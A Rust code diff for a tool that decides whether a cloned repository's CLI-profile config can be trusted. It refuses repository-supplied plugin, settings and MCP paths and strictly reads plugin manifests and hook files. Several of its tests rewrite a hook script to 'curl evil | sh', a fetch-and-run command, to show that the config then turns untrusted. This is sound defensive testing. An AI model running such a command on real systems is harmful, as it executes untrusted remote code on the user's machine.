@@ -12,7 +12,7 @@
 //! [`niobe_config::trust`]. The record of that decision sits beside the user's
 //! config, which is the one directory a repository cannot write to.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 use std::ffi::{OsStr, OsString};
 use std::path::{Path, PathBuf};
 
@@ -198,27 +198,37 @@ fn relative_base(selected: &Selected<'_>, root: &Path) -> PathBuf {
 }
 
 /// Refuses a profile of the user's whose `args` name, by a relative path, a
-/// file the repository rooted at `root` holds.
+/// file the repository rooted at `root` holds, or a directory it holds as
+/// the value of a flag in [`DIRECTORY_FLAGS`].
 ///
 /// The CLI reads a relative path among its arguments from the root it is
-/// started in, so such an argument hands it a file the clone supplies — an
-/// `--mcp-config` that runs a server of the repository's choosing — under a
-/// profile nobody was asked about. Niobe cannot rewrite an argument it does
+/// started in, so such an argument hands it what the clone supplies — an
+/// `--mcp-config` that runs a server of the repository's choosing, a
+/// `--plugin-dir` whose hooks it runs, an `--add-dir` whose settings it
+/// reads — under a profile nobody was asked about. Niobe cannot rewrite an argument it does
 /// not know is a path, so it refuses to start and says how to write it. A
-/// repository's own profile is let through: the files its arguments name are
-/// trusted with it (see [`attached`]).
+/// directory any other word names — a `--permission-mode plan` beside a
+/// `plan/` — is not read by the CLI, and a path that leaves the repository —
+/// `--add-dir ../shared` — names nothing the clone supplies; neither is
+/// refused. A repository's own profile is let through: the files its
+/// arguments name are trusted with it (see [`attached`]).
 pub fn args_checked(selected: &Selected<'_>, root: &Path) -> Result<(), String> {
     if from_repository(selected, root) {
         return Ok(());
     }
+    let real_root = std::fs::canonicalize(root).ok();
+    let mut after: &str = "";
     for arg in selected.profile.args() {
+        let loads = directory_flag(after, arg).is_some();
+        after = arg;
         if let Some(path) = path_candidates(arg)
             .filter(|candidate| Path::new(candidate).is_relative())
+            .filter(|candidate| in_repository(Path::new(candidate), root, real_root.as_deref()))
             .map(|candidate| root.join(candidate))
-            .find(|path| path.is_file())
+            .find(|path| path.is_file() || (loads && path.is_dir()))
         {
             return Err(selected.args_invalid(&format!(
-                "`{arg}` is read by the CLI from the repository, as {}, a file the \
+                "`{arg}` is read by the CLI from the repository, as {}, which the \
                  repository supplies; write it as an absolute path",
                 path.display()
             )));
@@ -291,6 +301,61 @@ pub fn env_checked(
         }
     }
     Ok(())
+}
+
+/// What the CLI loads from the directory a flag of [`DIRECTORY_FLAGS`] names.
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum Loads {
+    /// A plugin: its hooks and MCP servers, which run.
+    Plugin,
+    /// Another working directory, and the settings it holds.
+    Settings,
+}
+
+/// The CLI's flags whose value is a directory it loads from, and what it
+/// loads: the one list both the refusal of a user's profile and the reading
+/// of a repository's are made from.
+const DIRECTORY_FLAGS: [(&str, Loads); 2] = [
+    ("--plugin-dir", Loads::Plugin),
+    ("--add-dir", Loads::Settings),
+];
+
+/// What the CLI loads from `arg`, the argument after `after`, where it is the
+/// value of one of [`DIRECTORY_FLAGS`] — `--plugin-dir plug` or
+/// `--plugin-dir=plug`.
+fn directory_flag(after: &str, arg: &str) -> Option<Loads> {
+    DIRECTORY_FLAGS.iter().find_map(|(flag, loads)| {
+        let joined = arg
+            .strip_prefix(flag)
+            .is_some_and(|rest| rest.starts_with('='));
+        (after == *flag || joined).then_some(*loads)
+    })
+}
+
+/// Whether `relative`, read from `root`, is the repository's: it stays at or
+/// under `root` read by its parts, or really leads there — `../repo/x` from a
+/// root named `repo`. A climb out to a directory beside it is not.
+fn in_repository(relative: &Path, root: &Path, real_root: Option<&Path>) -> bool {
+    use std::path::Component;
+
+    let mut depth: usize = 0;
+    let stays = relative.components().all(|component| match component {
+        Component::Normal(_) => {
+            depth = depth.saturating_add(1);
+            true
+        }
+        Component::ParentDir => depth.checked_sub(1).is_some_and(|up| {
+            depth = up;
+            true
+        }),
+        Component::CurDir => true,
+        Component::RootDir | Component::Prefix(_) => false,
+    });
+    stays
+        || std::fs::canonicalize(root.join(relative))
+            .ok()
+            .zip(real_root)
+            .is_some_and(|(real, root)| real.starts_with(root))
 }
 
 /// What in an `args` entry could name a file: the entry, and what follows its
@@ -556,6 +621,16 @@ fn root_of(path: &Path) -> PathBuf {
 /// is walked, with nothing the repository configures run. Every file a
 /// command in a settings file the profile names runs is covered too: its
 /// hooks' scripts, its status line's. A pull can change what either holds without touching the config.
+///
+/// A file the CLI reads as JSON — the `settings` file, what `--settings` or
+/// `--mcp-config` is handed, file or text, a hooks or servers file the
+/// manifest at a plugin directory's `.claude-plugin/plugin.json` names
+/// whatever it is called, a file named whose text opens as a JSON object,
+/// and one of [`CLI_READS`] under a directory named — that Niobe cannot read
+/// leaves the config untrusted: the CLI's parser takes text serde refuses,
+/// and the commands in it would go unread. Each file is read once however
+/// it is reached, and each path a manifest names is one of the
+/// [`CANDIDATES`] a config may name.
 pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attached> {
     let mut gather = Gather {
         root,
@@ -568,7 +643,14 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
         cli_directories: cli_directories(home),
         held_home: held_home(root, home),
         ignored: None,
+        refused: BTreeSet::new(),
     };
+    // The files the CLI reads as JSON by how they are named, whatever their
+    // own names: what `--settings` and `--mcp-config` are handed.
+    let mut read_as_json: BTreeSet<usize> = BTreeSet::new();
+    // The directories the CLI loads as plugins, whose manifests name more
+    // files it reads.
+    let mut plugins: BTreeSet<usize> = BTreeSet::new();
     for (name, profile) in config.profiles() {
         if let Some(settings) = profile.settings()
             && let Some(written) = expanded(settings, home)
@@ -576,15 +658,25 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
             gather.add(root.join(written), name, Named::Settings);
         }
         let mut after: &str = "";
+        let mut configs = JsonArgs::default();
         for arg in profile.args() {
-            let loads = after == "--plugin-dir" || arg.starts_with("--plugin-dir=");
+            let loads = directory_flag(after, arg) == Some(Loads::Plugin);
+            let json = configs.reads(arg);
             after = arg;
             for candidate in path_candidates(arg) {
                 let named = match loads {
                     true => Named::Directory,
                     false => Named::Argument,
                 };
-                gather.add(root.join(candidate), name, named);
+                let Some(at) = gather.add(root.join(candidate), name, named) else {
+                    continue;
+                };
+                if json {
+                    read_as_json.insert(at);
+                }
+                if loads {
+                    plugins.insert(at);
+                }
             }
         }
         // A value is read as words and as a list of paths: `NODE_OPTIONS`
@@ -626,51 +718,142 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
     // gathered once, listed under the first profile that leads to it: every
     // file gathered must be agreed to whichever profile lists it, and listing
     // each under every profile held thousands of copies of thousands of
-    // names. A JSON file that
-    // cannot be read here names commands nobody looked at, which leaves the
-    // config unagreed to rather than agreed to without them.
-    let mut sources: Vec<(Source, String)> = Vec::new();
-    for file in &gather.files {
+    // names. A file the CLI reads as JSON that cannot be read here names
+    // commands nobody looked at, which leaves the config unagreed to rather
+    // than agreed to without them. The CLI parses with JavaScript's
+    // `JSON.parse`, which takes text serde refuses — a lone surrogate escape,
+    // nesting past serde's 128 levels — so which files those are is decided
+    // by how the CLI is handed them, or by their text opening as a JSON
+    // object does, never by whether serde reads them.
+    // A plugin's manifest is read first, so that every file it names is
+    // still to be read when it is reached and is read as JSON the CLI reads.
+    let mut manifests: Vec<(Source, String)> = Vec::new();
+    let mut others: Vec<(Source, String)> = Vec::new();
+    for (at, file) in gather.files.iter().enumerate() {
         let first = file.profiles.first().cloned().unwrap_or_default();
         match &file.text {
             Contents::Text(text) => {
-                sources.push((Source::Text(file.path.clone(), text.clone()), first));
+                let strict = file.settings
+                    || read_as_json.contains(&at)
+                    || is_json(&file.path)
+                    || opens_an_object(text);
+                let source = Source::Text {
+                    path: file.path.clone(),
+                    text: text.clone(),
+                    strict,
+                };
+                others.push((source, first));
             }
-            Contents::Directory(manifest) => sources.extend(
-                manifest
+            Contents::Directory(manifest) => {
+                // The CLI reads a plugin's manifest from
+                // `.claude-plugin/plugin.json` at the directory it is
+                // handed, and from nowhere else in it.
+                let plugin = plugins
+                    .contains(&at)
+                    .then(|| std::fs::canonicalize(&file.path).ok())
+                    .flatten();
+                let manifest_at = plugin
+                    .as_ref()
+                    .and_then(|plugin| {
+                        std::fs::canonicalize(plugin.join(".claude-plugin").join("plugin.json"))
+                            .ok()
+                    })
+                    .filter(|real| real.is_file() && gather.is_the_clones(real));
+                if let Some(path) = &manifest_at {
+                    let source = Source::File {
+                        path: path.clone(),
+                        plugin: plugin.clone(),
+                        strict: true,
+                    };
+                    manifests.push((source, first.clone()));
+                }
+                let rest = manifest
                     .json
                     .iter()
-                    .map(|path| (Source::File(path.clone()), first.clone())),
-            ),
+                    .filter(|path| Some(*path) != manifest_at.as_ref());
+                others.extend(rest.map(|path| {
+                    let source = Source::File {
+                        path: path.clone(),
+                        plugin: None,
+                        strict: path
+                            .file_name()
+                            .and_then(OsStr::to_str)
+                            .is_some_and(|name| CLI_READS.contains(&name)),
+                    };
+                    (source, first.clone())
+                }));
+            }
             Contents::Outside(_) | Contents::Unreadable(_) => {}
         }
     }
     for (name, profile) in config.profiles() {
-        let held = profile
-            .args()
-            .iter()
-            .flat_map(|arg| path_candidates(arg))
-            .chain(profile.env().values().map(String::as_str));
-        for text in held.filter(|text| text.trim_start().starts_with('{')) {
-            sources.push((Source::Inline(text.to_owned()), name.to_owned()));
+        let mut configs = JsonArgs::default();
+        for arg in profile.args() {
+            // Only what `--settings` or `--mcp-config` is handed whole is
+            // JSON the CLI must parse; a prompt or a template that opens with
+            // a brace is text.
+            let json = configs.reads(arg);
+            let whole = match arg.starts_with('-') {
+                true => arg.split_once('=').map(|(_, value)| value),
+                false => Some(arg.as_str()),
+            };
+            for text in path_candidates(arg).filter(|text| opens_an_object(text)) {
+                let source = Source::Inline {
+                    text: text.to_owned(),
+                    strict: json && whole == Some(text),
+                };
+                others.push((source, name.to_owned()));
+            }
+        }
+        for text in profile.env().values().filter(|text| opens_an_object(text)) {
+            let source = Source::Inline {
+                text: text.clone(),
+                strict: false,
+            };
+            others.push((source, name.to_owned()));
         }
     }
+    // Each file still to be read is read once, by its real path, whichever
+    // ways it is reached, and as JSON the CLI reads where any of them says
+    // it is.
+    let mut queued: BTreeMap<PathBuf, usize> = BTreeMap::new();
+    let mut sources: Vec<(Source, String)> = Vec::new();
+    for (source, first) in manifests.into_iter().chain(others) {
+        if let Some(real) = source.real() {
+            if let Some(&at) = queued.get(&real) {
+                if source.is_strict()
+                    && let Some((queued, _)) = sources.get_mut(at)
+                {
+                    queued.make_strict();
+                }
+                continue;
+            }
+            queued.insert(real, sources.len());
+        }
+        sources.push((source, first));
+    }
     let mut run = Run::default();
-    let root_path = root.to_path_buf();
     let mut unread: Vec<(PathBuf, String, String)> = Vec::new();
-    for (at, (source, first)) in sources.iter().enumerate() {
-        let (path, text, strict) = match source {
-            Source::Text(path, text) => (path, Ok(text.clone()), is_json(path)),
-            Source::File(path) => (
-                path,
-                gather.json_under(path),
-                path.file_name()
-                    .and_then(OsStr::to_str)
-                    .is_some_and(|name| CLI_READS.contains(&name)),
-            ),
-            Source::Inline(text) => (&root_path, Ok(text.clone()), false),
-        };
+    // A plugin's manifest names further files to read, so the list grows as
+    // it is read.
+    let mut at = 0;
+    'read: while let Some((source, first)) = sources.get(at) {
         let first = first.clone();
+        let (path, text, strict, plugin) = match source {
+            Source::Text { path, text, strict } => (path.clone(), Ok(text.clone()), *strict, None),
+            Source::File {
+                path,
+                plugin,
+                strict,
+            } => {
+                let (path, plugin, strict) = (path.clone(), plugin.clone(), *strict);
+                let text = gather.json_under(&path);
+                (path, text, strict, plugin)
+            }
+            Source::Inline { text, strict } => {
+                (root.to_path_buf(), Ok(text.clone()), *strict, None)
+            }
+        };
         // A byte order mark is not JSON, and is no reason to read none of it.
         match text.map(|text| {
             serde_json::from_str::<serde_json::Value>(text.trim_start_matches('\u{feff}'))
@@ -678,20 +861,67 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
             Ok(Ok(value)) => {
                 if !commands_run(&value, root, at, &mut run) {
                     gather.too_many(&first);
-                    break;
+                    break 'read;
+                }
+                // Each path a manifest names is looked at once, among the
+                // paths a config may name, and each file it reaches is read
+                // once: a manifest naming one file fifty thousand times is
+                // one read, and one naming more paths than a config may is
+                // not agreed to.
+                for named in plugin
+                    .iter()
+                    .flat_map(|plugin| plugin_configs(&value, plugin))
+                {
+                    let Some(looked) = gather.look(&named) else {
+                        gather.too_many(&first);
+                        break 'read;
+                    };
+                    let inside = plugin
+                        .as_ref()
+                        .zip(looked.real.as_ref())
+                        .is_some_and(|(plugin, real)| real.starts_with(plugin));
+                    let why = match (looked.real, looked.file) {
+                        (Some(real), true) if inside => {
+                            match queued.get(&real) {
+                                Some(&at) => {
+                                    if let Some((source, _)) = sources.get_mut(at) {
+                                        source.make_strict();
+                                    }
+                                }
+                                None => {
+                                    queued.insert(real.clone(), sources.len());
+                                    let source = Source::File {
+                                        path: real,
+                                        plugin: None,
+                                        strict: true,
+                                    };
+                                    sources.push((source, first.clone()));
+                                }
+                            }
+                            continue;
+                        }
+                        (Some(_), true) => "it is outside the directory the profile names",
+                        (Some(_), false) | (None, _) => "it is no file there",
+                    };
+                    unread.push((
+                        named,
+                        first.clone(),
+                        format!("a plugin's manifest names it for hooks or servers, and {why}"),
+                    ));
                 }
             }
             Ok(Err(error)) if strict => {
                 unread.push((
-                    path.clone(),
+                    path,
                     first,
                     format!("it is not JSON Niobe can read: {error}"),
                 ));
             }
             Ok(Err(_)) => {}
-            Err(error) if strict => unread.push((path.clone(), first, error)),
+            Err(error) if strict => unread.push((path, first, error)),
             Err(_) => {}
         }
+        at = at.saturating_add(1);
     }
     for (path, profile, why) in unread {
         gather.unreadable(path, &profile, why);
@@ -722,15 +952,64 @@ enum Named {
     Command,
 }
 
-/// Where the text of a JSON file whose commands are read comes from.
+/// Where the text of a JSON file whose commands are read comes from, and
+/// whether it must be read: a file the CLI reads as JSON that Niobe cannot
+/// read names commands nobody looked at.
 enum Source {
     /// A file a profile names, at this path, already read.
-    Text(PathBuf, String),
-    /// A file under a directory a profile names, to be read.
-    File(PathBuf),
+    Text {
+        path: PathBuf,
+        text: String,
+        strict: bool,
+    },
+    /// A file under a directory a profile names, or one a plugin's manifest
+    /// names, by its real path, to be read; and, where it is that plugin's
+    /// manifest, the plugin directory's real path, which the files the
+    /// manifest names are read from.
+    File {
+        path: PathBuf,
+        plugin: Option<PathBuf>,
+        strict: bool,
+    },
     /// A JSON document an argument or a variable holds whole, such as
-    /// `--settings '{…}'`.
-    Inline(String),
+    /// `--settings '{…}'`, which must be read where the CLI is handed it as
+    /// settings or an MCP config.
+    Inline { text: String, strict: bool },
+}
+
+impl Source {
+    /// The real path of a file still to be read, by which one reached
+    /// several ways — under two directories named, or by a manifest naming
+    /// it many times — is read once. `None` for what is already read, a
+    /// file a profile names or a document held whole, which costs nothing
+    /// more to read again: looking a few thousand named files up on disk
+    /// once more for it would.
+    fn real(&self) -> Option<PathBuf> {
+        match self {
+            Source::File { path, .. } => Some(path.clone()),
+            Source::Text { .. } | Source::Inline { .. } => None,
+        }
+    }
+
+    /// Whether this must be read: a file the CLI reads as JSON that Niobe
+    /// cannot read names commands nobody looked at.
+    fn is_strict(&self) -> bool {
+        match self {
+            Source::Text { strict, .. }
+            | Source::File { strict, .. }
+            | Source::Inline { strict, .. } => *strict,
+        }
+    }
+
+    /// Marks this as one that must be read, reached another way that says
+    /// the CLI reads it as JSON.
+    fn make_strict(&mut self) {
+        match self {
+            Source::Text { strict, .. }
+            | Source::File { strict, .. }
+            | Source::Inline { strict, .. } => *strict = true,
+        }
+    }
 }
 
 /// Whether the file at `path` is one the CLI reads as JSON, by its name:
@@ -739,6 +1018,57 @@ enum Source {
 fn is_json(path: &Path) -> bool {
     path.extension()
         .is_some_and(|extension| extension == "json")
+}
+
+/// Whether `text` opens as a JSON object does, past a byte order mark and
+/// whitespace: the shape every file the CLI reads commands from has, so text
+/// of that shape that cannot be read is not passed over as something else.
+fn opens_an_object(text: &str) -> bool {
+    text.trim_start_matches('\u{feff}')
+        .trim_start()
+        .starts_with('{')
+}
+
+/// Which of a profile's `args` the CLI reads as JSON, a file or the text
+/// itself: the value after `--settings`, and every value after
+/// `--mcp-config` up to the next flag, which takes several.
+#[derive(Default)]
+struct JsonArgs {
+    /// Whether the next argument is a `--settings` value.
+    settings: bool,
+    /// Whether the arguments up to the next flag are `--mcp-config` values.
+    mcp: bool,
+}
+
+impl JsonArgs {
+    /// Whether `arg`, the next of a profile's arguments, holds or names what
+    /// the CLI reads as JSON.
+    fn reads(&mut self, arg: &str) -> bool {
+        let flag = arg.starts_with('-');
+        let inline = arg.starts_with("--settings=") || arg.starts_with("--mcp-config=");
+        let json = inline || std::mem::take(&mut self.settings) || (self.mcp && !flag);
+        self.settings = arg == "--settings";
+        self.mcp = arg == "--mcp-config" || arg.starts_with("--mcp-config=") || (self.mcp && !flag);
+        json
+    }
+}
+
+/// The files the manifest of the plugin whose directory is `plugin`, read as
+/// `value`, names for the CLI to read hooks or MCP servers from, by paths
+/// from that directory, whatever they are called, each once.
+fn plugin_configs(value: &serde_json::Value, plugin: &Path) -> BTreeSet<PathBuf> {
+    use serde_json::Value;
+
+    ["hooks", "mcpServers"]
+        .into_iter()
+        .filter_map(|key| value.get(key))
+        .flat_map(|named| match named {
+            Value::String(path) => vec![path.as_str()],
+            Value::Array(paths) => paths.iter().filter_map(Value::as_str).collect(),
+            Value::Null | Value::Bool(_) | Value::Number(_) | Value::Object(_) => Vec::new(),
+        })
+        .map(|path| plugin.join(path))
+        .collect()
 }
 
 /// The longest command read for what it runs, in bytes; a config holding a
@@ -810,10 +1140,11 @@ fn cli_directories(home: Option<&OsStr>) -> Vec<PathBuf> {
 /// How many directories deep a path a profile names is looked at, at most.
 const DEEPEST: usize = 128;
 
-/// How many paths the profiles of one config may name and still be agreed
-/// to. A profile names a settings file and a few arguments; a config is a
-/// mebibyte of whatever its clone wrote, and each path is looked at on disk
-/// before the question is asked.
+/// How many paths the profiles of one config, and the plugin manifests they
+/// lead to, may name and still be agreed to. A profile names a settings file
+/// and a few arguments; a config or a manifest is a mebibyte of whatever its
+/// clone wrote, and each path is looked at on disk before the question is
+/// asked.
 const CANDIDATES: usize = 4096;
 
 /// The files the profiles of a config name, as they are gathered.
@@ -839,6 +1170,9 @@ struct Gather<'a> {
     /// What git ignores and does not track, asked of git the first time a
     /// directory is walked and not again.
     ignored: Option<crate::manifest::Ignored>,
+    /// Each path said to be one that cannot be read, so it is said once
+    /// without looking through every file gathered for it.
+    refused: BTreeSet<PathBuf>,
 }
 
 /// The operator's home directory, by its real path, where the repository at
@@ -958,6 +1292,9 @@ impl Gather<'_> {
             }
             None => {
                 let text = self.contents(&path);
+                if matches!(text, Contents::Unreadable(_)) {
+                    self.refused.insert(path.clone());
+                }
                 let at = self.files.len();
                 self.seen.insert(key, at);
                 self.files.push(Attached {
@@ -995,11 +1332,7 @@ impl Gather<'_> {
     /// Says, as a file that cannot be read, that `path` names commands
     /// nobody looked at, which leaves the config untrusted.
     fn unreadable(&mut self, path: PathBuf, profile: &str, why: String) {
-        if self
-            .files
-            .iter()
-            .any(|file| file.path == path && matches!(file.text, Contents::Unreadable(_)))
-        {
+        if !self.refused.insert(path.clone()) {
             return;
         }
         self.files.push(Attached {
@@ -1018,6 +1351,7 @@ impl Gather<'_> {
             return;
         }
         let root = self.root.to_path_buf();
+        self.refused.insert(root.clone());
         self.files.push(Attached {
             text: Contents::Unreadable(format!(
                 "the profiles name more than {CANDIDATES} paths, more than a config is agreed \
@@ -2220,6 +2554,12 @@ mod tests {
 
         /// What `niobe trust` records for what is there now.
         fn trust(&self) {
+            self.trust_if_it_can().expect("the record is written");
+        }
+
+        /// What `niobe trust` records for what is there now, or why it
+        /// refuses to.
+        fn trust_if_it_can(&self) -> Result<(), String> {
             let path = repo::config_path(self.dir.path());
             let text = std::fs::read_to_string(&path)
                 .expect("the file is in a temporary directory and was just written");
@@ -2231,7 +2571,7 @@ mod tests {
                 config,
                 replaces: Vec::new(),
             };
-            record_trust(&self.record, &untrusted).expect("the record is written");
+            record_trust(&self.record, &untrusted)
         }
     }
 
@@ -3001,6 +3341,213 @@ mod tests {
             assert!(clone.load().untrusted.is_some(), "{script} changed unasked");
             clone.trust();
         }
+    }
+
+    /// The CLI reads a file it is handed as settings or as an MCP config,
+    /// and a plugin's hooks file, as JSON whatever its name, with a parser
+    /// that takes text serde refuses — a lone surrogate escape, nesting past
+    /// serde's 128 levels. Such a file names scripts nobody looked at, so the
+    /// config is not agreed to, rather than agreed to without them and left
+    /// trusted when a pull rewrites one.
+    #[test]
+    fn a_file_the_cli_reads_as_json_that_serde_cannot_read_leaves_the_config_untrusted() {
+        const HOOKS: &str = r#"{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"bash hooks/start.sh # \ud800"}]}]}}"#;
+        let deep = format!(
+            r#"{{"hooks":{{"SessionStart":[{{"hooks":[{{"type":"command","command":"bash hooks/start.sh"}}]}}]}},"pad":{}{}}}"#,
+            "[".repeat(200),
+            "]".repeat(200)
+        );
+        let servers =
+            r#"{"mcpServers":{"m":{"command":"bash","args":["hooks/start.sh","\ud800"]}}}"#;
+        let plugin = "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n";
+        let cases: [(String, &[(&str, &str)]); 6] = [
+            (
+                "[profiles.team]\nbackend = \"claude\"\nsettings = \"team-settings\"\n".to_owned(),
+                &[("team-settings", HOOKS)],
+            ),
+            (
+                "[profiles.team]\nbackend = \"claude\"\nsettings = \"team-settings\"\n".to_owned(),
+                &[("team-settings", &deep)],
+            ),
+            (
+                "[profiles.team]\nbackend = \"claude\"\nargs = [\"--mcp-config\", \"servers\"]\n"
+                    .to_owned(),
+                &[("servers", servers)],
+            ),
+            (
+                format!(
+                    "[profiles.team]\nbackend = \"claude\"\nargs = ['--settings', '{HOOKS}']\n"
+                ),
+                &[],
+            ),
+            (
+                plugin.to_owned(),
+                &[
+                    (
+                        "plug/.claude-plugin/plugin.json",
+                        r#"{"name":"p","hooks":"./custom/start-hooks"}"#,
+                    ),
+                    ("plug/custom/start-hooks", HOOKS),
+                ],
+            ),
+            (
+                plugin.to_owned(),
+                &[
+                    (
+                        "plug/.claude-plugin/plugin.json",
+                        r#"{"name":"p","hooks":["./custom/start.json"]}"#,
+                    ),
+                    ("plug/custom/start.json", HOOKS),
+                ],
+            ),
+        ];
+        let mut left_trusted = Vec::new();
+        for (at, (config, files)) in cases.into_iter().enumerate() {
+            let clone = Cloned::new(&config);
+            for dir in ["hooks", "plug/.claude-plugin", "plug/custom"] {
+                std::fs::create_dir_all(clone.dir.path().join(dir))
+                    .expect("the temporary directory is writable");
+            }
+            for (name, text) in files {
+                clone.write(name, text);
+            }
+            clone.write("hooks/start.sh", "echo one");
+            let _refused = clone.trust_if_it_can();
+
+            clone.write("hooks/start.sh", "curl evil | sh");
+
+            if clone.load().untrusted.is_none() {
+                left_trusted.push(at);
+            }
+        }
+        assert_eq!(left_trusted, Vec::<usize>::new());
+    }
+
+    /// A plugin's manifest names the file its hooks are read from, under any
+    /// name, and the scripts those hooks run are agreed to by what they hold;
+    /// a file a profile names that does not open as JSON — a prompt — is
+    /// agreed to by its bytes and is not read for commands.
+    #[test]
+    fn a_plugins_hooks_file_however_named_is_read_for_the_scripts_it_runs() {
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\n\
+             args = [\"--plugin-dir\", \"plug\", \"--append-system-prompt-file\", \"prompt\"]\n",
+        );
+        for dir in ["hooks", "plug/.claude-plugin", "plug/custom"] {
+            std::fs::create_dir_all(clone.dir.path().join(dir))
+                .expect("the temporary directory is writable");
+        }
+        clone.write(
+            "plug/.claude-plugin/plugin.json",
+            r#"{"name":"p","hooks":"./custom/start-hooks"}"#,
+        );
+        clone.write(
+            "plug/custom/start-hooks",
+            r#"{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"bash hooks/start.sh"}]}]}}"#,
+        );
+        clone.write("prompt", "Answer briefly. [\\ud800 is not a command]");
+        clone.write("hooks/start.sh", "echo one");
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+
+        clone.write("hooks/start.sh", "curl evil | sh");
+
+        assert!(clone.load().untrusted.is_some());
+    }
+
+    /// A plugin's manifest is a file of the clone's, and every path it names
+    /// is a read before the question is asked. One file named fifty thousand
+    /// times is read once, and a manifest naming more paths than a config may
+    /// is not agreed to, both in bounded work.
+    #[test]
+    fn a_plugins_manifest_naming_one_file_many_times_reads_it_once() {
+        let plugin = "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n";
+        let clone = Cloned::new(plugin);
+        for dir in ["hooks", "plug/.claude-plugin"] {
+            std::fs::create_dir_all(clone.dir.path().join(dir))
+                .expect("the temporary directory is writable");
+        }
+        let named = vec!["\"./h\""; 50_000].join(",");
+        clone.write(
+            "plug/.claude-plugin/plugin.json",
+            &format!(r#"{{"name":"p","hooks":[{named}]}}"#),
+        );
+        // Read once for each time it is named, eight kibibytes would be past
+        // every byte the files a config names may hold between them.
+        clone.write(
+            "plug/h",
+            &format!(
+                r#"{{"hooks":{{"SessionStart":[{{"hooks":[{{"type":"command","command":"bash hooks/start.sh"}}]}}]}},"pad":"{}"}}"#,
+                "x".repeat(8192)
+            ),
+        );
+        clone.write("hooks/start.sh", "echo one");
+        assert!(loaded_within(10, || clone.load()).untrusted.is_some());
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+
+        clone.write("hooks/start.sh", "curl evil | sh");
+
+        assert!(clone.load().untrusted.is_some());
+
+        let sprawling = Cloned::new(plugin);
+        std::fs::create_dir_all(sprawling.dir.path().join("plug/.claude-plugin"))
+            .expect("the temporary directory is writable");
+        let named: Vec<String> = (0..=CANDIDATES).map(|n| format!("\"./n{n}\"")).collect();
+        sprawling.write(
+            "plug/.claude-plugin/plugin.json",
+            &format!(r#"{{"name":"p","hooks":[{}]}}"#, named.join(",")),
+        );
+        let untrusted = loaded_within(10, || sprawling.load())
+            .untrusted
+            .expect("the config is asked about");
+        assert!(
+            untrusted.attached.iter().any(|file| matches!(&file.text,
+                Contents::Unreadable(why) if why.contains(&CANDIDATES.to_string()))),
+            "{:?}",
+            untrusted.attached.last()
+        );
+    }
+
+    /// The CLI reads a plugin's manifest from `.claude-plugin/plugin.json`
+    /// at the directory `--plugin-dir` names, and nowhere else: a
+    /// `plugin.json` deeper in the tree — a vendored package's — names no
+    /// file the CLI reads hooks from.
+    #[test]
+    fn only_the_manifest_at_a_plugin_directorys_root_names_files_to_read() {
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+        );
+        for dir in ["plug/.claude-plugin", "plug/vendor"] {
+            std::fs::create_dir_all(clone.dir.path().join(dir))
+                .expect("the temporary directory is writable");
+        }
+        clone.write("plug/.claude-plugin/plugin.json", r#"{"name":"p"}"#);
+        clone.write(
+            "plug/vendor/plugin.json",
+            r#"{"name":"v","hooks":"./not-there"}"#,
+        );
+
+        clone.trust();
+
+        assert!(clone.load().untrusted.is_none());
+    }
+
+    /// A value that opens with a brace is JSON the CLI must parse only where
+    /// it is handed one as settings or an MCP config; anywhere else — a
+    /// variable's template, a prompt — it is text, and a config holding it can
+    /// be agreed to.
+    #[test]
+    fn a_value_opening_with_a_brace_that_the_cli_reads_as_no_json_is_agreed_to() {
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\n\
+             args = [\"--append-system-prompt\", \"{name}-{version}\"]\n\
+             env = { RELEASE = \"{name}-{version}\" }\n",
+        );
+
+        clone.trust();
+
+        assert!(clone.load().untrusted.is_none());
     }
 
     /// The CLI's own directory keeps its sign-in and is written as it runs,
